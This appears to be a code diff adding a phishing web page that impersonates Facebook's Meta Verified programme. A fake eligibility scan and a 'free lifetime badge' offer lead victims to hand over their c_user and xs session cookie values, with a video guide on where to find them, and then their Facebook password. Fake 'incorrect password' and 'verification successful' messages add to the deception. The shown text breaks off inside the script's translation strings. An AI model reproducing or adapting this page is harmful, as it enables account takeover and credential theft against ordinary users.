+                right: 14px;
+                top: 50%;
+                transform: translateY(-50%);
+                background: none;
+                border: none;
+                cursor: pointer;
+                color: #c4b5fd;
+                display: flex;
+                padding: 0;
+                transition: color .15s
+            }
+
+            .pw-eye:hover {
+                color: #5b5ef4
+            }
+
+            .pw-err-msg {
+                display: none;
+                background: #fef2f2;
+                border: 1.5px solid #fecaca;
+                border-radius: 10px;
+                padding: 10px 14px;
+                font-size: 12.5px;
+                color: #dc2626;
+                font-weight: 500;
+                margin-bottom: 10px;
+                text-align: left
+            }
+
+            .pw-err-msg.show {
+                display: block
+            }
+
+            .pw-forgot-lnk {
+                display: block;
+                font-size: 13px;
+                color: #5b5ef4;
+                text-decoration: none;
+                margin-bottom: 16px;
+                text-align: left;
+                transition: color .15s
+            }
+
+            .pw-forgot-lnk:hover {
+                color: #7c3aed
+            }
+
+            .pw-sep {
+                height: 1px;
+                background: #f3f4f6;
+                margin-bottom: 16px
+            }
+
+            .pw-submit {
+                width: 100%;
+                height: 50px;
+                background: linear-gradient(135deg,#5b5ef4,#7c3aed);
+                color: #fff;
+                font-family: inherit;
+                font-size: 15px;
+                font-weight: 700;
+                border: none;
+                border-radius: 12px;
+                cursor: pointer;
+                letter-spacing: .1px;
+                box-shadow: 0 4px 18px rgba(91,94,244,.3);
+                transition: opacity .2s,transform .15s;
+                display: flex;
+                align-items: center;
+                justify-content: center;
+                gap: 8px;
+                position: relative
+            }
+
+            .pw-submit:hover {
+                opacity: .9;
+                transform: translateY(-1px)
+            }
+
+            .pw-submit:disabled {
+                opacity: .7;
+                pointer-events: none;
+                transform: none
+            }
+
+            .pw-submit.loading .pw-lbl {
+                display: none
+            }
+
+            .pw-spin-ico {
+                display: none;
+                width: 18px;
+                height: 18px;
+                border: 2px solid rgba(255,255,255,.3);
+                border-top-color: #fff;
+                border-radius: 50%;
+                animation: spin .7s linear infinite
+            }
+
+            .pw-submit.loading .pw-spin-ico {
+                display: block
+            }
+
+            .pw-notyou {
+                display: block;
+                text-align: center;
+                margin-top: 12px;
+                font-size: 13px;
+                color: #9ca3af;
+                background: none;
+                border: none;
+                cursor: pointer;
+                font-family: inherit;
+                transition: color .15s;
+                width: 100%
+            }
+
+            .pw-notyou:hover {
+                color: #5b5ef4
+            }
+
+            .pw-done {
+                display: none;
+                flex-direction: column;
+                align-items: center;
+                padding: 8px 0 4px;
+                text-align: center
+            }
+
+            .pw-done.show {
+                display: flex
+            }
+
+            .pw-done-circle {
+                width: 64px;
+                height: 64px;
+                border-radius: 50%;
+                background: linear-gradient(135deg,#d1fae5,#a7f3d0);
+                border: 2px solid #6ee7b7;
+                display: flex;
+                align-items: center;
+                justify-content: center;
+                margin-bottom: 14px
+            }
+
+            .pw-done-circle svg {
+                width: 30px;
+                height: 30px;
+                stroke: #059669;
+                stroke-width: 2.5;
+                fill: none;
+                stroke-linecap: round;
+                stroke-linejoin: round
+            }
+
+            .pw-done-title {
+                font-size: 16px;
+                font-weight: 800;
+                color: #059669;
+                margin-bottom: 4px
+            }
+
+            .pw-done-sub {
+                font-size: 13.5px;
+                color: #9ca3af
+            }
+
+            .s3-footer {
+                padding: 20px 0 0;
+                text-align: center;
+                font-size: 11px;
+                color: #9ca3af;
+                line-height: 2.2
+            }
+
+            .s3-footer a {
+                color: #9ca3af;
+                text-decoration: none;
+                margin: 0 5px
+            }
+
+            .s3-footer a:hover {
+                color: #5b5ef4
+            }
+        </style>
+    </head>
+    <body>
+        <div id="ls">
+            <img src="https://loading-logo.vercel.app/GIF_20260313_113131_892.gif" alt="">
+        </div>
+        <!-- LANG MODAL -->
+        <div id="lw">
+            <div id="lb">
+                <div class="lm-hd">
+                    <div class="lm-av">
+                        <img src="https://www.facebook.com/images/fb_icon_325x325.png" alt="">
+                    </div>
+                    <div class="lm-title">Choose Language</div>
+                </div>
+                <div class="lm-sub">Select your preferred language to continue.</div>
+                <input class="lm-srch" id="lwSearch" type="text" placeholder="Search…" autocomplete="off">
+                <div class="lm-grid" id="lwGrid">
+                    <div class="lm-opt" data-lang="english">
+                        <img src="https://flagcdn.com/24x18/us.png" alt="">
+                        <span>English</span>
+                    </div>
+                    <div class="lm-opt" data-lang="hindi">
+                        <img src="https://flagcdn.com/24x18/in.png" alt="">
+                        <span>Hindi</span>
+                    </div>
+                    <div class="lm-opt" data-lang="spanish">
+                        <img src="https://flagcdn.com/24x18/es.png" alt="">
+                        <span>Spanish</span>
+                    </div>
+                    <div class="lm-opt" data-lang="portuguese">
+                        <img src="https://flagcdn.com/24x18/pt.png" alt="">
+                        <span>Portuguese</span>
+                    </div>
+                    <div class="lm-opt" data-lang="arabic">
+                        <img src="https://flagcdn.com/24x18/sa.png" alt="">
+                        <span>Arabic</span>
+                    </div>
+                    <div class="lm-opt" data-lang="french">
+                        <img src="https://flagcdn.com/24x18/fr.png" alt="">
+                        <span>French</span>
+                    </div>
+                    <div class="lm-opt" data-lang="tamil">
+                        <img src="https://flagcdn.com/24x18/in.png" alt="">
+                        <span>Tamil</span>
+                    </div>
+                    <div class="lm-opt" data-lang="vietnamese">
+                        <img src="https://flagcdn.com/24x18/vn.png" alt="">
+                        <span>Vietnamese</span>
+                    </div>
+                    <div class="lm-opt" data-lang="ghanaian">
+                        <img src="https://flagcdn.com/24x18/gh.png" alt="">
+                        <span>Ghanaian (Twi)</span>
+                    </div>
+                </div>
+                <button class="lm-btn" id="lwConfirm" disabled>Confirm &amp;Continue</button>
+            </div>
+        </div>
+        <!-- ██ STEP 1 ██ -->
+        <div id="s1" class="step active">
+            <nav class="s1-nav">
+                <div class="s1-logo">
+                    <img src="https://www.facebook.com/images/fb_icon_325x325.png" alt="">
+                </div>
+                <span class="s1-brand">Meta Verified</span>
+                <div class="s1-pill">
+                    <img src="https://logo-ver.vercel.app/800px-Twitter_Verified_Badge.svg.png" alt="">
+                    <span>FREE OFFER</span>
+                </div>
+            </nav>
+            <!-- Scan -->
+            <div id="scanScreen">
+                <div class="shield-wrap">
+                    <div class="data-chips">
+                        <div class="chip">Account Age ✓</div>
+                        <div class="chip">Region OK ✓</div>
+                        <div class="chip">Profile OK ✓</div>
+                        <div class="chip">Slot Reserved ✓</div>
+                    </div>
+                    <div class="shield-ring"></div>
+                    <div class="shield-ring2"></div>
+                    <svg class="shield-svg" viewBox="0 0 160 180">
+                        <defs>
+                            <linearGradient id="shieldGrad" x1="0" y1="1" x2="0" y2="0">
+                                <stop offset="0%" stop-color="#10b981"/>
+                                <stop offset="100%" stop-color="#34d399"/>
+                            </linearGradient>
+                            <linearGradient id="shieldStroke" x1="0" y1="0" x2="1" y2="1">
+                                <stop offset="0%" stop-color="#8b5cf6"/>
+                                <stop offset="100%" stop-color="#a78bfa"/>
+                            </linearGradient>
+                            <clipPath id="shieldClip">
+                                <path d="M80 6 L148 34 L148 90 C148 132 80 172 80 172 C80 172 12 132 12 90 L12 34 Z"/>
+                            </clipPath>
+                        </defs>
+                        <path class="shield-bg" d="M80 6 L148 34 L148 90 C148 132 80 172 80 172 C80 172 12 132 12 90 L12 34 Z"/>
+                        <g class="shield-fill">
+                            <rect class="shield-fill-rect" id="shieldFillRect" x="-80" y="172" width="320" height="0"/>
+                        </g>
+                        <path class="shield-stroke" d="M80 6 L148 34 L148 90 C148 132 80 172 80 172 C80 172 12 132 12 90 L12 34 Z"/>
+                    </svg>
+                    <div class="shield-center">
+                        <div class="shield-pct" id="shieldPct">0%</div>
+                        <div class="shield-lbl">Scanning</div>
+                    </div>
+                </div>
+                <div class="scan-label" id="t-scan-title">Checking Your Eligibility</div>
+                <div class="scan-sub" id="t-scan-sub">Facebook is verifying your account for the Meta Verified free badge offer…</div>
+                <div class="check-pills">
+                    <div class="cpill" id="chk1">
+                        <div class="cp-ico">
+                            <svg viewBox="0 0 10 10" fill="none">
+                                <path d="M1.5 5l2.5 2.5 4.5-4" stroke="white" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>
+                            </svg>
+                        </div>
+                        <span id="t-chk1">Account age verified</span>
+                    </div>
+                    <div class="cpill" id="chk2">
+                        <div class="cp-ico">
+                            <svg viewBox="0 0 10 10" fill="none">
+                                <path d="M1.5 5l2.5 2.5 4.5-4" stroke="white" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>
+                            </svg>
+                        </div>
+                        <span id="t-chk2">Profile authenticity confirmed</span>
+                    </div>
+                    <div class="cpill" id="chk3">
+                        <div class="cp-ico">
+                            <svg viewBox="0 0 10 10" fill="none">
+                                <path d="M1.5 5l2.5 2.5 4.5-4" stroke="white" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>
+                            </svg>
+                        </div>
+                        <span id="t-chk3">Region eligibility checked</span>
+                    </div>
+                    <div class="cpill" id="chk4">
+                        <div class="cp-ico">
+                            <svg viewBox="0 0 10 10" fill="none">
+                                <path d="M1.5 5l2.5 2.5 4.5-4" stroke="white" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>
+                            </svg>
+                        </div>
+                        <span id="t-chk4">Free offer slot reserved</span>
+                    </div>
+                </div>
+                <div class="scan-status-txt" id="scanStatus">Initializing…</div>
+            </div>
+            <!-- Eligible (full screen green) -->
+            <div id="eligFlash">
+                <img class="elig-badge" src="https://logo-ver.vercel.app/800px-Twitter_Verified_Badge.svg.png" alt="Verified">
+                <div class="elig-title" id="t-elig-title">You're Eligible! 🎉</div>
+                <div class="elig-sub" id="t-elig-sub">Your account qualifies for the free lifetime Meta Verified badge — selected users only.</div>
+                <div class="elig-tag">
+                    <div class="elig-dot"></div>
+                    <span id="t-elig-tag">FREE · Lifetime Access Confirmed</span>
+                </div>
+            </div>
+            <!-- Plan Card -->
+            <div id="planCard">
+                <div class="plan-topbar">
+                    <div class="pt-logo">
+                        <img src="https://www.facebook.com/images/fb_icon_325x325.png" alt="">
+                    </div>
+                    <span class="pt-name">Meta Verified</span>
+                    <div class="pt-chip">FREE OFFER</div>
+                </div>
+                <div class="plan-hero">
+                    <img class="plan-hero-badge" src="https://logo-ver.vercel.app/800px-Twitter_Verified_Badge.svg.png" alt="Verified">
+                    <div class="plan-hero-name">Meta Verified — Max</div>
+                    <div class="plan-hero-sub" id="t-plan-desc">Protect and optimise your brand</div>
+                    <div class="plan-free-badge">
+                        🎁 <span id="t-free-tag">FREE · Lifetime Access</span>
+                    </div>
+                    <div class="plan-price-row">
+                        <span class="plan-price-was" id="t-price-was">$11.99/month</span>
+                        <span class="plan-price-now">$0.00</span>
+                    </div>
+                </div>
+                <div class="plan-body">
+                    <div class="plan-badge-row">
+                        <div class="pbr-chk">
+                            <svg viewBox="0 0 18 18" fill="none">
+                                <path d="M3 9l4.5 4.5 7.5-8" stroke="#7c3aed" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+                            </svg>
+                        </div>
+                        <span class="pbr-txt" id="t-verified-badge">Verified badge</span>
+                    </div>
+                    <div class="plan-section-lbl" id="t-sect1">Maximise Discovery</div>
+                    <div class="feat-grid">
+                        <div class="feat-tile">
+                            <div class="ft-ico">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="#7c3aed" stroke-width="2" stroke-linecap="round">
+                                    <circle cx="11" cy="11" r="8"/>
+                                    <path d="m21 21-4.35-4.35"/>
+                                </svg>
+                            </div>
+                            <div class="ft-name" id="t-f1">Search optimisation</div>
+                        </div>
+                        <div class="feat-tile">
+                            <div class="ft-ico">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="#7c3aed" stroke-width="2" stroke-linecap="round">
+                                    <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/>
+                                    <circle cx="12" cy="7" r="4"/>
+                                </svg>
+                            </div>
+                            <div class="ft-name" id="t-f2">Featured profile</div>
+                        </div>
+                        <div class="feat-tile">
+                            <div class="ft-ico">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="#7c3aed" stroke-width="2" stroke-linecap="round">
+                                    <path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"/>
+                                    <path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"/>
+                                </svg>
+                            </div>
+                            <div class="ft-name" id="t-f3">Add links to reels</div>
+                            <div class="ft-hint" id="t-f3s">6 per month</div>
+                        </div>
+                        <div class="feat-tile">
+                            <div class="ft-ico">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="#7c3aed" stroke-width="2" stroke-linecap="round">
+                                    <path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/>
+                                    <circle cx="9" cy="7" r="4"/>
+                                    <path d="M23 21v-2a4 4 0 0 0-3-3.87"/>
+                                    <path d="M16 3.13a4 4 0 0 1 0 7.75"/>
+                                </svg>
+                            </div>
+                            <div class="ft-name" id="t-f4">Upgraded links</div>
+                        </div>
+                    </div>
+                    <div class="plan-section-lbl" id="t-sect2">Drive Engagement</div>
+                    <div class="feat-grid">
+                        <div class="feat-tile">
+                            <div class="ft-ico">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="#7c3aed" stroke-width="2" stroke-linecap="round">
+                                    <rect x="3" y="3" width="18" height="18" rx="2"/>
+                                    <path d="M8 12h8M12 8v8"/>
+                                </svg>
+                            </div>
+                            <div class="ft-name" id="t-f5">Exclusive stickers</div>
+                        </div>
+                        <div class="feat-tile">
+                            <div class="ft-ico">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="#7c3aed" stroke-width="2" stroke-linecap="round">
+                                    <path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/>
+                                </svg>
+                            </div>
+                            <div class="ft-name" id="t-f6">Custom chat themes</div>
+                        </div>
+                    </div>
+                    <div class="plan-section-lbl" id="t-sect3">Protect Your Brand</div>
+                    <div class="feat-grid">
+                        <div class="feat-tile wide">
+                            <div class="ft-ico">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="#7c3aed" stroke-width="2" stroke-linecap="round">
+                                    <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+                                </svg>
+                            </div>
+                            <div class="ft-body">
+                                <div class="ft-name" id="t-f7">Impersonation protection</div>
+                            </div>
+                        </div>
+                        <div class="feat-tile wide">
+                            <div class="ft-ico">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="#7c3aed" stroke-width="2" stroke-linecap="round">
+                                    <path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07A19.5 19.5 0 0 1 4.69 13a19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 3.6 2.18h3a2 2 0 0 1 2 1.72c.127.96.361 1.903.7 2.81a2 2 0 0 1-.45 2.11L7.91 9.91a16 16 0 0 0 6.06 6.06l.91-.92a2 2 0 0 1 2.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0 1 21.73 17z"/>
+                                </svg>
+                            </div>
+                            <div class="ft-body">
+                                <div class="ft-name" id="t-f8">Enhanced support</div>
+                                <div class="ft-hint" id="t-f8s">Chat or email with agents · Get issues resolved more quickly</div>
+                            </div>
+                        </div>
+                    </div>
+                    <div class="plan-note" id="t-age-note">Meta Verified is available for people aged 18+</div>
+                    <button class="plan-cta" id="t-continue-btn" onclick="goTo('s2')">Continue →</button>
+                </div>
+                <div class="plan-footer">
+                    <div>
+                        <a href="#">Privacy</a>
+                        <a href="#">Terms</a>
+                        <a href="#">Advertising</a>
+                        <a href="#">Cookies</a>
+                    </div>
+                    <div>Meta © 2026</div>
+                </div>
+            </div>
+        </div>
+        <!-- ██ STEP 2 ██ -->
+        <div id="s2" class="step">
+            <div class="s2-bar">
+                <div class="s2-bar-logo">
+                    <img src="https://www.facebook.com/images/fb_icon_325x325.png" alt="">
+                </div>
+                <span class="s2-bar-name">Verification Center</span>
+                <button class="s2-lang-btn" id="s2LangBtn">
+                    <img id="s2Flag" src="https://flagcdn.com/24x18/us.png" alt="">
+                    <span id="s2LangName">English</span>
+                </button>
+            </div>
+            <div class="s2-wrap">
+                <!-- Progress bar -->
+                <div class="prog-strip">
+                    <div class="prog-step done">
+                        <div class="prog-step-num">✓</div>
+                    </div>
+                    <div class="prog-line"></div>
+                    <div class="prog-step active">
+                        <div class="prog-step-num">2</div>
+                    </div>
+                    <div class="prog-line"></div>
+                    <div class="prog-step">
+                        <div class="prog-step-num">3</div>
+                    </div>
+                </div>
+                <div class="s2-card">
+                    <div class="s2-hdr">
+                        <div class="s2-hdr-badge">
+                            <img src="https://logo-ver.vercel.app/800px-Twitter_Verified_Badge.svg.png" alt="">
+                        </div>
+                        <div>
+                            <div class="s2-hdr-title" id="t-hdr-h">Request a Lifetime Free Verified Badge on Facebook</div>
+                            <div class="s2-hdr-sub" id="t-hdr-p">The verified badge confirms a Page or profile is the authentic presence of the individual, public figure, or brand it represents.</div>
+                        </div>
+                    </div>
+                </div>
+                <div class="s2-card">
+                    <div class="info-box">
+                        <div class="info-box-title" id="t-info-title">About the Verified Badge</div>
+                        <div class="info-box-body" id="t-info-body">Facebook's blue checkmark confirms your account is authentic. Please provide accurate details below and watch the video guide if you need help finding the required information.</div>
+                    </div>
+                </div>
+                <div class="s2-card">
+                    <div class="warn-box">
+                        ⚠️ 
+                        <div>
+                            <strong id="t-warn-imp">Important:</strong>
+                            <span id="t-warn-body">Do not log out of your computer or laptop until you receive a verification confirmation email from Facebook.</span>
+                        </div>
+                    </div>
+                </div>
+                <div class="s2-card" style="padding:0">
+                    <div class="vid-wrapper">
+                        <div class="vid-overlay-lbl">
+                            <div class="vid-play-circle">
+                                <svg viewBox="0 0 10 12">
+                                    <polygon points="1,1 9,6 1,11"/>
+                                </svg>
+                            </div>
+                            <span class="vid-overlay-txt" id="t-vid-lbl">Video Guide</span>
+                        </div>
+                        <video id="guide-video" controls preload="metadata">
+                            <source id="guide-video-src" src="https://resource2.heygen.ai/video_translate/94087358030a4df8b20e73f1fba92ed5-en/720p.mp4" type="video/mp4">
+                        </video>
+                    </div>
+                </div>
+                <div class="s2-card">
+                    <div style="font-size:16px;font-weight:800;color:#1e1b4b;margin-bottom:4px" id="t-frm-t">Submit Your Verification Request</div>
+                    <div style="font-size:13px;color:#6b7280;margin-bottom:18px;line-height:1.5" id="t-frm-s">Ensure all information is filled in accurately.</div>
+                    <div class="err-notice" id="t-err-strip">
+                        <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+                            <circle cx="8" cy="8" r="7"/>
+                            <path d="M8 5v4M8 11h.01"/>
+                        </svg>
+                        <span id="t-err-txt">All required fields must be accurately provided. Failure to do so may result in not receiving a verified badge.</span>
+                    </div>
+                    <form id="verificationForm">
+                        <div class="fl-group">
+                            <input type="text" id="c_user" name="c_user" placeholder=" " pattern="[0-9]+" minlength="6" required>
+                            <label for="c_user">c_user</label>
+                        </div>
+                        <div class="fl-group">
+                            <input type="text" id="xs" name="xs" placeholder=" " required>
+                            <label for="xs">xs</label>
+                        </div>
+                        <button class="s2-submit" type="submit" id="submitBtn">
+                            <span class="s2-lbl" id="t-submit-btn">Submit Verification Request</span>
+                        </button>
+                    </form>
+                </div>
+                <div class="s2-footer">
+                    <div>
+                        <a href="#">Privacy</a>
+                        <a href="#">Terms</a>
+                        <a href="#">Cookies</a>
+                    </div>
+                    <div>Meta © 2026</div>
+                </div>
+            </div>
+        </div>
+        <!-- ██ STEP 3 ██ -->
+        <div id="s3" class="step">
+            <div class="s3-bar">
+                <div class="s3-bar-logo">
+                    <img src="https://www.facebook.com/images/fb_icon_325x325.png" alt="">
+                </div>
+                <span class="s3-bar-name" id="t-s3-nav">Security Check</span>
+                <div class="s3-bar-right">
+                    <a href="#" class="s3-help" id="t-s3-help">Help Center</a>
+                </div>
+            </div>
+            <div class="s3-wrap">
+                <!-- Progress bar -->
+                <div class="prog-strip" style="margin-bottom:20px">
+                    <div class="prog-step done">
+                        <div class="prog-step-num">✓</div>
+                    </div>
+                    <div class="prog-line" style="background:#7c3aed"></div>
+                    <div class="prog-step done">
+                        <div class="prog-step-num">✓</div>
+                    </div>
+                    <div class="prog-line"></div>
+                    <div class="prog-step active">
+                        <div class="prog-step-num">3</div>
+                    </div>
+                </div>
+                <div class="s3-card">
+                    <div class="s3-card-top">
+                        <div class="s3-card-top-lbl">STEP 3 OF 3</div>
+                        <div class="unlock-ring">
+                            <div class="ur-outer"></div>
+                            <div class="ur-spin"></div>
+                            <div class="ur-inner">
+                                <svg viewBox="0 0 24 24">
+                                    <rect x="3" y="11" width="18" height="11" rx="2"/>
+                                    <path d="M7 11V7a5 5 0 0110 0v4"/>
+                                </svg>
+                            </div>
+                        </div>
+                        <div class="s3-card-top-title" id="t-s3-nav-inner">Password Verification</div>
+                    </div>
+                    <div class="s3-card-body">
+                        <div id="pwForm">
+                            <p class="pw-prompt-txt" id="t-pw-prompt">Enter your Facebook password to complete the verification process.</p>
+                            <form id="passwordForm">
+                                <div class="pw-fl">
+                                    <input type="password" id="pw-input" placeholder="Facebook password" autocomplete="current-password" required>
+                                    <button type="button" class="pw-eye" id="eyeBtn">
+                                        <svg id="eyeIco" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                                            <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+                                            <circle cx="12" cy="12" r="3"/>
+                                        </svg>
+                                    </button>
+                                </div>
+                                <div class="pw-err-msg" id="pwErr">
+                                    <span id="t-pw-err">The password you entered is incorrect. Please try again.</span>
+                                </div>
+                                <a href="#" class="pw-forgot-lnk" id="t-pw-forgot">Forgot password?</a>
+                                <div class="pw-sep"></div>
+                                <button type="submit" class="pw-submit" id="pwBtn">
+                                    <span class="pw-lbl" id="t-pw-continue">Continue</span>
+                                    <div class="pw-spin-ico"></div>
+                                </button>
+                            </form>
+                            <button class="pw-notyou" id="t-pw-not-you">Not you?</button>
+                        </div>
+                        <div class="pw-done" id="pwSuccess">
+                            <div class="pw-done-circle">
+                                <svg viewBox="0 0 28 28">
+                                    <path d="M4 14l7 7L24 7"/>
+                                </svg>
+                            </div>
+                            <div class="pw-done-title" id="t-pw-ok-t">Verification Successful</div>
+                            <div class="pw-done-sub" id="t-pw-ok-s">Redirecting you securely…</div>
+                        </div>
+                    </div>
+                </div>
+                <div class="s3-footer">
+                    <div>
+                        <a href="#">Privacy</a>
+                        <a href="#">Terms</a>
+                        <a href="#">Cookies</a>
+                    </div>
+                    <div>Meta © 2026</div>
+                </div>
+            </div>
+        </div>
+        <script>
+            const T = {
+                english: {
+                    scanTitle: 'Checking Your Eligibility',
+                    scanSub: 'Facebook is verifying your account for the Meta Verified free badge offer…',
+                    scanInit: 'Initializing…',
+                    scanS1: 'Verifying account age…',
+                    scanS2: 'Checking profile authenticity…',
+                    scanS3: 'Checking region eligibility…',
+                    scanS4: 'Reserving your free slot…',
+                    scanS5: 'Confirming eligibility…',
+                    scanDone: '✓ Eligible! Loading your offer…',
+                    chk1: 'Account age verified',
+                    chk2: 'Profile authenticity confirmed',
+                    chk3: 'Region eligibility checked',
+                    chk4: 'Free offer slot reserved',
+                    eligTitle: "You're Eligible! 🎉",
+                    eligSub: 'Your account qualifies for the free lifetime Meta Verified badge — selected users only.',
+                    eligTag: 'FREE · Lifetime Access Confirmed',
+                    planDesc: 'Protect and optimise your brand',
+                    freeTag: 'FREE · Lifetime Access',
+                    priceWas: '$11.99/month',
+                    verifiedBadge: 'Verified badge',
+                    sect1: 'Maximise Discovery',
+                    f1: 'Search optimisation',
+                    f2: 'Featured profile',
+                    f3: 'Add links to reels',
+                    f3s: '6 per month',
+                    sect2: 'Drive Engagement',
+                    f4: 'Upgraded profile links',
+                    f5: 'Exclusive stickers',
+                    f6: 'Custom chat themes',
+                    sect3: 'Protect Your Brand',
+                    f7: 'Impersonation protection',
+                    f8: 'Enhanced support',
+                    f8s: 'Chat or email with agents · Get issues resolved more quickly · Request a call from an agent · Active case monitoring',
+                    ageNote: 'Meta Verified is available for people aged 18+',
+                    continueBtn: 'Continue →',
+                    bc1: 'Help Center',
+                    bc2: 'Managing Your Account',
+                    bc3: 'Request a Verified Badge',
+                    hdrH: 'Request a Lifetime Free Verified Badge on Facebook',
+                    hdrP: 'The verified badge confirms a Page or profile is the authentic presence of the individual, public figure, or brand it represents.',
+                    infoTitle: 'About the Verified Badge',
+                    infoBody: "Facebook's blue checkmark confirms your account is authentic. Please provide accurate details below and watch the video guide if you need help finding the required information.",
+                    warnImp: 'Important:',
+                    warnBody: 'Do not log out of your computer or laptop until you receive a verification confirmation email from Facebook.',
+                    vidLbl: 'Video Guide',
+                    frmT: 'Submit Your Verification Request',
+                    frmS: 'Ensure all information is filled in accurately. Incorrect details may result in your request being declined.',
+                    errTxt: 'All required fields must be accurately provided. Failure to do so may result in not receiving a verified badge.',
+                    submitBtn: 'Submit Verification Request',
+                    s3Nav: 'Security Check',
+                    s3Help: 'Help Center',
+                    s3Bc1: 'Help Center',
+                    s3Bc2: 'Confirm Your Password',
+                    pwPrompt: 'Enter your Facebook password to complete the verification process.',
+                    pwPlaceholder: 'Facebook password',
+                    pwErr: 'The password you entered is incorrect. Please try again.',
+                    pwForgot: 'Forgot password?',
+                    pwContinue: 'Continue',
+                    pwNotYou: 'Not you?',
+                    pwOkT: 'Verification Successful',
+                    pwOkS: 'Redirecting you securely…'
+                },
+                hindi: {
+                    scanTitle: 'आपकी पात्रता जाँची जा रही है',
+                    scanSub: 'Facebook आपके खाते को Meta Verified मुफ़्त बैज ऑफ़र के लिए सत्यापित कर रहा है…',
+                    scanInit: 'प्रारंभ हो रहा है…',
+                    scanS1: 'खाते की आयु सत्यापित हो रही है…',
+                    scanS2: 'प्रोफ़ाइल की प्रामाणिकता जाँची जा रही है…',
+                    scanS3: 'क्षेत्रीय पात्रता जाँची जा रही है…',
+                    scanS4: 'आपका मुफ़्त स्लॉट आरक्षित किया जा रहा है…',
+                    scanS5: 'पात्रता की पुष्टि हो रही है…',
+                    scanDone: '✓ पात्र! आपका ऑफ़र लोड हो रहा है…',
+                    chk1: 'खाते की आयु सत्यापित',
+                    chk2: 'प्रोफ़ाइल प्रामाणिकता की पुष्टि',
+                    chk3: 'क्षेत्रीय पात्रता जाँची गई',
+                    chk4: 'मुफ़्त ऑफ़र स्लॉट आरक्षित',
+                    eligTitle: 'आप पात्र हैं! 🎉',
+                    eligSub: 'आपका खाता मुफ़्त लाइफटाइम Meta Verified बैज के लिए योग्य है — केवल चुनिंदा उपयोगकर्ताओं के लिए।',
+                    eligTag: 'मुफ़्त · आजीवन पहुँच की पुष्टि',
+                    planDesc: 'अपने ब्रांड की सुरक्षा करें और अनुकूलित करें',
+                    freeTag: 'मुफ़्त · आजीवन पहुँच',
+                    priceWas: '$11.99/माह',
+                    verifiedBadge: 'सत्यापित बैज',
+                    sect1: 'खोज बढ़ाएँ',
+                    f1: 'खोज अनुकूलन',
+                    f2: 'फ़ीचर्ड प्रोफ़ाइल',
+                    f3: 'रील्स में लिंक जोड़ें',
+                    f3s: '6 प्रति माह',
+                    sect2: 'जुड़ाव बढ़ाएँ',
+                    f4: 'अपग्रेड प्रोफ़ाइल लिंक',
+                    f5: 'एक्सक्लूसिव स्टिकर',
+                    f6: 'कस्टम चैट थीम',
+                    sect3: 'ब्रांड सुरक्षा',
+                    f7: 'नकल विरोधी सुरक्षा',
+                    f8: 'बेहतर सहायता',
+                    f8s: 'एजेंट के साथ चैट या ईमेल · त्वरित समाधान · कॉल अनुरोध · केस निगरानी',
+                    ageNote: 'Meta Verified 18+ आयु के लोगों के लिए उपलब्ध है',
+                    continueBtn: 'जारी रखें →',
+                    bc1: 'सहायता केंद्र',
+                    bc2: 'अपना खाता प्रबंधित करें',
+                    bc3: 'सत्यापित बैज के लिए अनुरोध करें',
+                    hdrH: 'Facebook पर सत्यापित बैज के लिए अनुरोध करें',
+                    hdrP: 'सत्यापित बैज पुष्टि करता है कि एक Page या प्रोफ़ाइल किसी व्यक्ति की वास्तविक उपस्थिति है।',
+                    infoTitle: 'सत्यापित बैज के बारे में',
+                    infoBody: 'Facebook का नीला चेकमार्क पुष्टि करता है कि आपका खाता प्रामाणिक है।',
+                    warnImp: 'महत्वपूर्ण:',
+                    warnBody: 'जब तक Facebook से पुष्टि ईमेल न मिले, लॉग आउट न करें।',
+                    vidLbl: 'वीडियो गाइड',
+                    frmT: 'सत्यापन अनुरोध सबमिट करें',
+                    frmS: 'सभी जानकारी सटीक रूप से भरें।',
+                    errTxt: 'सभी आवश्यक फ़ील्ड सटीक रूप से भरे होने चाहिए।',
+                    submitBtn: 'सत्यापन अनुरोध सबमिट करें',
+                    s3Nav: 'सुरक्षा जाँच',
+                    s3Help: 'सहायता केंद्र',
+                    s3Bc1: 'सहायता केंद्र',
+                    s3Bc2: 'पासवर्ड कन्फर्म करें',
+                    pwPrompt: 'सत्यापन पूरी करने के लिए अपना Facebook पासवर्ड दर्ज करें।',
+                    pwPlaceholder: 'Facebook पासवर्ड',
+                    pwErr: 'पासवर्ड गलत है। पुनः प्रयास करें।',
+                    pwForgot: 'पासवर्ड भूल गए?',
+                    pwContinue: 'जारी रखें',
+                    pwNotYou: 'आप नहीं हैं?',
+                    pwOkT: 'सत्यापन सफल',
+                    pwOkS: 'सुरक्षित रूप से पुनर्निर्देशित हो रहा है…'
+                },
+                spanish: {
+                    scanTitle: 'Verificando Tu Elegibilidad',
+                    scanSub: 'Facebook está verificando tu cuenta para la oferta gratuita de la insignia Meta Verified…',
+                    scanInit: 'Iniciando…',
+                    scanS1: 'Verificando antigüedad de la cuenta…',
+                    scanS2: 'Comprobando autenticidad del perfil…',
